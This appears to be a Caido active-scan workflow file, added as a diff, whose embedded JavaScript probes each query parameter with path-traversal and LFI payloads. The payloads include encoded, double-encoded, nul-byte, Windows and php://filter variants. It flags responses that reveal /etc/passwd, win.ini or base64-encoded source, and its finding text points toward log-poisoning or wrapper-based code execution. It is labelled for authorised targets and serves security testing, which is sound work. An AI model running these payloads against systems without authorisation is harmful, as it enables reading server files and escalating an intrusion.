@@ -1,0 +1,91 @@
+{
+  "description": "Injects directory-traversal sequences into each query parameter to try to read well-known files (/etc/passwd on *nix, win.ini on Windows). It covers plain, encoded, double-encoded and nul-byte variants and checks the response body for file signatures.",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 0
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 2
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "active_start",
+        "definition_id": "caido/active-start",
+        "display": {
+          "x": 80,
+          "y": 40
+        },
+        "id": 0,
+        "inputs": [],
+        "name": "Active Start",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "active_end",
+        "definition_id": "caido/active-end",
+        "display": {
+          "x": 80,
+          "y": 340
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Active End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 80,
+          "y": 180
+        },
+        "id": 2,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$active_start.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$active_start.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * ============================================================================\n *  ACTIVE WORKFLOW \u2014 Path Traversal / LFI Prober\n * ============================================================================\n *  WHAT IT DOES\n *    Injects directory-traversal sequences into each query parameter to try to\n *    read well-known files (/etc/passwd on *nix, win.ini on Windows). It covers\n *    plain, encoded, double-encoded and nul-byte variants and checks the\n *    response body for file signatures.\n *\n *  HOW TO RUN\n *    Right-click request -> Run workflow -> Path Traversal Prober.\n *    Build: Active Start -> Javascript(this) -> Active End.\n *\n *  \u26a0 Authorised targets only. Reads server files if vulnerable.\n *\n *  @param {HttpInput} input\n *  @param {SDK} sdk\n * ============================================================================\n */\nexport async function run({ request }, sdk) {\n  if (!request) { sdk.console.log(\"Traversal Prober: no request.\"); return; }\n\n  const bodyToString = (body) => {\n    if (!body) return \"\";\n    try { if (typeof body.toText === \"function\") return body.toText(); } catch (e) {}\n    try { if (typeof body.toRaw === \"function\") return sdk.asString(body.toRaw()); } catch (e) {}\n    try { return sdk.asString(body); } catch (e) {}\n    return String(body);\n  };\n\n  // Signatures proving we read a system file.\n  const PASSWD = /root:.*:0:0:/;              // /etc/passwd\n  const WININI = /\\[(fonts|extensions|mci extensions|files)\\]/i; // win.ini\n  const PHP_SRC = /<\\?php/;                    // source via php filter wrappers\n\n  const payloads = [\n    `../../../../../../etc/passwd`,\n    `....//....//....//....//etc/passwd`,            // filter bypass (strip \"../\")\n    `..%2f..%2f..%2f..%2f..%2fetc%2fpasswd`,         // url-encoded\n    `%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd`,\n    `..%252f..%252f..%252fetc%252fpasswd`,           // double-encoded\n    `/etc/passwd`,                                   // absolute path\n    `../../../../../../etc/passwd%00`,               // nul-byte (old PHP)\n    `..\\\\..\\\\..\\\\..\\\\..\\\\windows\\\\win.ini`,          // Windows\n    `..%5c..%5c..%5c..%5cwindows%5cwin.ini`,\n    `php://filter/convert.base64-encode/resource=index.php`, // LFI source read\n  ];\n\n  const sendWithParam = async (paramName, payload) => {\n    const spec = request.toSpec();\n    const query = request.getQuery() || \"\";\n    const parts = query.split(\"&\").filter(Boolean);\n    let replaced = false;\n    const rebuilt = parts.map((p) => {\n      const eq = p.indexOf(\"=\");\n      const name = eq === -1 ? p : p.slice(0, eq);\n      if (name === paramName) { replaced = true; return name + \"=\" + encodeURIComponent(payload); }\n      return p;\n    });\n    if (!replaced) rebuilt.push(paramName + \"=\" + encodeURIComponent(payload));\n    const newQuery = rebuilt.join(\"&\");\n    try { spec.setQuery(newQuery); }\n    catch (e) { try { spec.setPath(request.getPath() + \"?\" + newQuery); } catch (e2) {} }\n    return sdk.requests.send(spec);\n  };\n\n  const query = request.getQuery() || \"\";\n  const names = query.split(\"&\").filter(Boolean).map((p) => (p.indexOf(\"=\") === -1 ? p : p.slice(0, p.indexOf(\"=\"))));\n  if (!names.length) { sdk.console.log(\"Traversal Prober: no query params.\"); return; }\n\n  for (const name of names) {\n    for (const p of payloads) {\n      let res;\n      try { res = await sendWithParam(name, p); } catch (e) { continue; }\n      const body = bodyToString(res.response.getBody());\n      let hit = null;\n      if (PASSWD.test(body)) hit = \"/etc/passwd (root:...:0:0:)\";\n      else if (WININI.test(body)) hit = \"Windows win.ini\";\n      else if (/base64-encode/.test(p) && /^[A-Za-z0-9+/=\\s]{40,}$/.test(body.trim().slice(0, 200))) hit = \"base64 source via php filter\";\n      if (hit) {\n        sdk.console.log(`[Traversal] param \"${name}\" read ${hit} via ${p}`);\n        await sdk.findings.create({\n          title: `Path traversal / LFI \u2014 param \"${name}\"`,\n          description:\n            `Param \"${name}\" on ${request.getPath()} (${request.getHost()}) returned ${hit} when injected with:\\n  ${p}\\n\\n` +\n            `Escalate: read source/config, then look for log-poisoning or wrapper-based RCE (see ` +\n            `vulnerabilities/path-traversal.md). Fix: canonicalise paths, allow-list filenames, never ` +\n            `concatenate user input into file paths.`,\n          reporter: \"Active: Path Traversal Prober\",\n          request: res.request,\n        });\n        return;\n      }\n    }\n  }\n  sdk.console.log(\"Traversal Prober: no file-read confirmed. Try other params / POST body / wordlists.\");\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "Javascript",
+        "version": "0.1.0"
+      }
+    ]
+  },
+  "id": "7406ac95-822a-44ff-ad27-c6cf366f4c58",
+  "kind": "active",
+  "name": "Path Traversal / LFI Prober"
+}
